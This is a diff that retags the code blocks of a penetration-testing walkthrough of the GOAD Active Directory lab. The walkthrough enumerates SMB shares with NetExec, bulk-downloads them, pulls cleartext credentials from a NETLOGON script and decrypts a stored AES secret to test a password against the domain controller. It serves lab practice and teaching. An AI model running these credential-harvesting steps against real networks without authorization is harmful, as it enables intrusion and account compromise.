@@ -20,7 +20,7 @@ Some interesting targets to keep in mind, eddard.stark is a domain admin for the
 
 We can start by listing shares we have access to since we also have SMB access. 
 
-```
+```console
 $ nxc smb 192.168.56.11 192.168.56.22 -u brandon.stark -p iseedeadpeople --shares
 SMB  192.168.56.22  445  CASTELBLACK   [*] Windows 10 / Server 2019 Build 17763 x64 (name:CASTELBLACK)
 SMB  192.168.56.11  445  WINTERFELL    [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL)
@@ -46,11 +46,11 @@ SMB  192.168.56.11  445  WINTERFELL    SYSVOL     READ          Logon server sha
 
 nxc has a useful module called `spider_plus` that enumerates all shares the creds we provide have access to. It walks the directory tree recursively, finding every file, then we can pass in the right options with `-o` to download everything locally so we can avoid the headache of sifting through an smb connection.
 
-```
+```bash
 nxc smb 192.168.56.11 192.168.56.22 -u brandon.stark -p 'iseedeadpeople' -d north.sevenkingdoms.local -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=/home/kali/GOAD/loot/shares
 ```
 
-```
+```text
 SPIDER_PLUS  192.168.56.22  445  CASTELBLACK  [+] Saved share-file metadata to "/home/kali/GOAD/loot/shares/192.168.56.22.json".
 SPIDER_PLUS  192.168.56.22  445  CASTELBLACK  [*] SMB Shares:           5 (ADMIN$, all, C$, IPC$, public)
 SPIDER_PLUS  192.168.56.22  445  CASTELBLACK  [*] SMB Readable Shares:  3 (all, IPC$, public)
@@ -69,7 +69,7 @@ SPIDER_PLUS  192.168.56.11  445  WINTERFELL   [+] All files processed successful
 
 Now we can look at the shares to see if there are any interesting files
 
-```
+```console
 $ tree
 .
 ├── NETLOGON
@@ -106,7 +106,7 @@ $ tree
 19 directories, 12 files
 ```
 
-```
+```console
 $ ls
 arya.txt
 ```
@@ -114,7 +114,7 @@ arya.txt
 We see 3 potentially interesting files, `arya.txt`, `script.ps1`, and `secret.ps1`
 
 `arya.txt` shows the following message:
-```
+```text
 Subject: Quick Departure
 
 Hey Arya,
@@ -132,7 +132,7 @@ John
 
 
 `script.ps1` shows a user:password in cleartext:
-```
+```powershell
 # fake script in netlogon with creds
 $task = '/c TODO'
 $taskName = "fake task"
@@ -144,7 +144,7 @@ $password = "_L0ngCl@w_"
 
 
 `secret.ps1` has an encrypted secret:
-```
+```powershell
 # cypher script
 # $domain="sevenkingdoms.local"
 # $EncryptionKeyBytes = New-Object Byte[] 32
@@ -166,7 +166,7 @@ The key data is a list of 32 random bytes (0-255, or a 256-bit AES key), and the
 
 So we can input the key and secret, then run the two necessary commandlets to get the secret data
 
-```
+```powershell
 $ pwsh
 PowerShell 7.6.10
 
@@ -180,7 +180,7 @@ powerkingftw135
 Looking through all of the users on each domain, we can see T.L. likely refers to `tywin.lannister` OR `tyron.lannister`
 
 
-```
+```text
 Results — 16 users (sevenkingdoms.local)
 
 NT AUTHORITY
@@ -198,7 +198,7 @@ ROBERT.BARATHEON
 
 To confirm, I ran a quick nxc command. 
 
-```
+```console
 $ nxc smb 192.168.56.10 -u tyron.lannister -p powerkingftw135
 SMB  192.168.56.10  445  KINGSLANDING  [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING)
 SMB  192.168.56.10  445  KINGSLANDING  [-] sevenkingdoms.local\tyron.lannister:powerkingftw135
